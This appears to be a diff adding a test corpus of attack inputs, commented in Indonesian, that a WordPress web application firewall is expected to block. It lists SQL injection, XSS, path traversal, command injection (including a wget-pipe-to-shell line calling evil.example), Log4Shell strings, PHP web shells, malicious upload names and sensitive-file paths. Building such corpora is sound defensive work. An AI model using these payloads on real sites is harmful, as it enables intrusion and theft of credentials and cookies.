@@ -1,0 +1,68 @@
+# Korpus serangan: setiap baris WAJIB diblokir (skor >= ambang).
+# Format: target<TAB>key<TAB>value
+# target: query | body | cookie | path | ua | filename
+query	id	1' OR '1'='1
+query	id	1" or "a"="a
+query	id	1 UNION SELECT user_login,user_pass FROM wp_users
+query	id	1%27%20UNION%20SELECT%201,2--
+query	id	-1 UNION/**/SELECT/**/1,2,3
+query	id	1/*!50000UNION*/ /*!50000SELECT*/ 1,2
+query	id	1) UNION ALL SELECT NULL,NULL,CONCAT(user_login,0x3a,user_pass) FROM wp_users-- -
+query	id	1 AND SLEEP(5)
+query	id	1' AND (SELECT 1 FROM (SELECT SLEEP(5))a)-- -
+query	id	1;WAITFOR DELAY '0:0:5'--
+query	q	1 AND extractvalue(1,concat(0x7e,version()))
+query	q	1 AND updatexml(1,concat(0x7e,(SELECT user())),1)
+query	id	1 AND 1=1--
+query	cat	5 or 1=1#
+query	id	1; DROP TABLE wp_users
+query	id	1 UNION SELECT table_name FROM information_schema.tables
+query	id	1' INTO OUTFILE '/var/www/html/s.php'
+query	id	1 AND load_file('/etc/passwd')
+body	log	admin' or '1'='1
+body	user_login	admin'--
+cookie	tracking_id	x' OR 'x'='x
+query	s	<script>alert(document.cookie)</script>
+query	s	"><img src=x onerror=alert(1)>
+query	s	&lt;script&gt;alert(1)&lt;/script&gt;
+query	s	%3Cscript%3Ealert(1)%3C%2Fscript%3E
+query	s	<body onload=alert('x')>
+body	comment	<svg/onload=alert(1)>
+body	comment	<a href="#" onmouseover="document.location='https://evil.example/?c='+document.cookie">klik</a>
+query	redirect	<iframe src=javascript:alert(1)>
+query	u	data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
+query	file	../../../../etc/passwd
+query	page	....//....//wp-config.php
+query	tpl	..%2f..%2f..%2f..%2fwp-config.php
+query	file	php://filter/convert.base64-encode/resource=wp-config.php
+query	file	phar://wp-content/uploads/evil.jpg
+query	file	expect://id
+query	cmd	;cat /etc/passwd
+query	cmd	| /bin/bash -i
+query	cmd	$(wget http://evil.example/x.sh -O- | sh)
+ua	ua	${jndi:ldap://evil.example/a}
+query	x	${${lower:j}ndi:ldap://evil.example/a}
+body	data	O:8:"stdClass":1:{s:1:"a";s:1:"b";}
+query	x	<?php system($_GET['c']); ?>
+body	code	eval(base64_decode('ZWNobyAxOw=='))
+body	payload	<?= shell_exec($_REQUEST['x']) ?>
+filename	file	shell.php
+filename	file	image.php.jpg
+filename	file	foto.phtml
+filename	file	.htaccess
+filename	file	../../wp-config.php
+path	path	/.env
+path	path	/.env.production
+path	path	/.git/config
+path	path	/wp-config.php.bak
+path	path	/wp-config.php~
+path	path	/backup.sql
+path	path	/wordpress.zip
+path	path	/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
+path	path	/phpinfo.php
+path	path	/adminer.php
+path	path	/wp-content/debug.log
+path	path	/wp-content/plugins/x/../../../../etc/passwd
+ua	ua	sqlmap/1.7.2#stable (https://sqlmap.org)
+ua	ua	WPScan v3.8.25 (https://wpscan.com/wordpress-security-scanner)
+ua	ua	Mozilla/5.0 (compatible; Nuclei - Open-source project (github.com/projectdiscovery/nuclei))
